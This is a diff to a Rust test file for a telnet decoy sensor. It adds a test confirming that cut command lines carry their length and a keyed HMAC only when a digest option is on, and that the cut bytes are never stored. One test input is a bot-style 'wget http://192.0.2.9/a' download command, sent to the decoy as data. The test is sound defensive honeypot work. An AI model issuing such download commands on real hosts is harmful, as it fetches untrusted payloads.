@@ -667,7 +667,15 @@ async fn command_lines_become_command_attempts_only_when_turned_on() {
 
 /// Send each `(username, password)` pair to a fresh decoy session and return its events.
 async fn login_lines(config: TelnetConfig, lines: &[&[u8]]) -> Vec<Event> {
-    let h = start(config, PasswordPolicy::Plain).await;
+    login_lines_with(config, PasswordPolicy::Plain, lines).await
+}
+
+async fn login_lines_with(
+    config: TelnetConfig,
+    policy: PasswordPolicy,
+    lines: &[&[u8]],
+) -> Vec<Event> {
+    let h = start(config, policy).await;
     let mut s = TcpStream::connect(h.addr).await.unwrap();
     let mut seen = Vec::new();
     for user in lines {
@@ -806,4 +814,62 @@ async fn suppression_list_contains_the_hmac_of_a_telnet_login() {
     let (other, _) =
         chimera_sensor::suppression::build(&key, TENANT, "päss wörd!\n".as_bytes()).unwrap();
     assert!(!other.hmac_sha256.contains(&hmac));
+}
+
+/// #58 phase 1 (field rev 2, proposed): with `command_digest` on, a command line the decoy cut carries its full length
+/// and an HMAC-SHA256 of every byte received (under the TEST-ONLY key, never a plain SHA-256); a line kept whole
+/// carries neither; with `command_digest` off (the default) nothing is added.
+#[tokio::test]
+async fn a_cut_command_line_carries_its_length_and_keyed_hash_only_when_turned_on() {
+    let long = format!("wget http://192.0.2.9/a; {}", "x".repeat(300));
+    let short = "enable";
+    let key: Vec<u8> = (0u8..32).collect();
+    assert!(!TelnetConfig::default().command_digest);
+    for digest_on in [true, false] {
+        let config = TelnetConfig {
+            command_events: true,
+            command_digest: digest_on,
+            max_line_bytes: 64,
+            max_attempts: 4,
+            ..fast_config()
+        };
+        let events = login_lines_with(config, keyed(), &[short.as_bytes(), long.as_bytes()]).await;
+        let commands = command_attempts(&events);
+        assert_eq!(commands.len(), 2);
+        // Kept whole: no new members in either setting.
+        assert!(!commands[0].truncated);
+        assert_eq!(
+            (commands[0].line_bytes, &commands[0].line_hmac),
+            (None, &None)
+        );
+        assert!(commands[1].truncated);
+        for c in &commands {
+            c.check().unwrap();
+        }
+        if digest_on {
+            assert_eq!(
+                commands[1].line_bytes,
+                Some(u32::try_from(long.len()).unwrap())
+            );
+            let h = commands[1].line_hmac.as_ref().unwrap();
+            assert_eq!(
+                h.hmac_sha256,
+                chimera_sensor::capture::hmac_sha256_hex(&key, long.as_bytes())
+            );
+            assert_ne!(
+                h.hmac_sha256,
+                chimera_sensor::capture::sha256_hex(long.as_bytes())
+            );
+            assert_eq!(h.key_id, common::TEST_ONLY_KEY_ID);
+            // The bytes that were not kept appear nowhere in the events.
+            let all = serde_json::to_string(&events).unwrap();
+            assert!(!all.contains(&"x".repeat(100)), "the cut bytes are stored");
+        } else {
+            assert_eq!(
+                (commands[1].line_bytes, &commands[1].line_hmac),
+                (None, &None)
+            );
+        }
+        Validator::new().check_all(&events);
+    }
 }
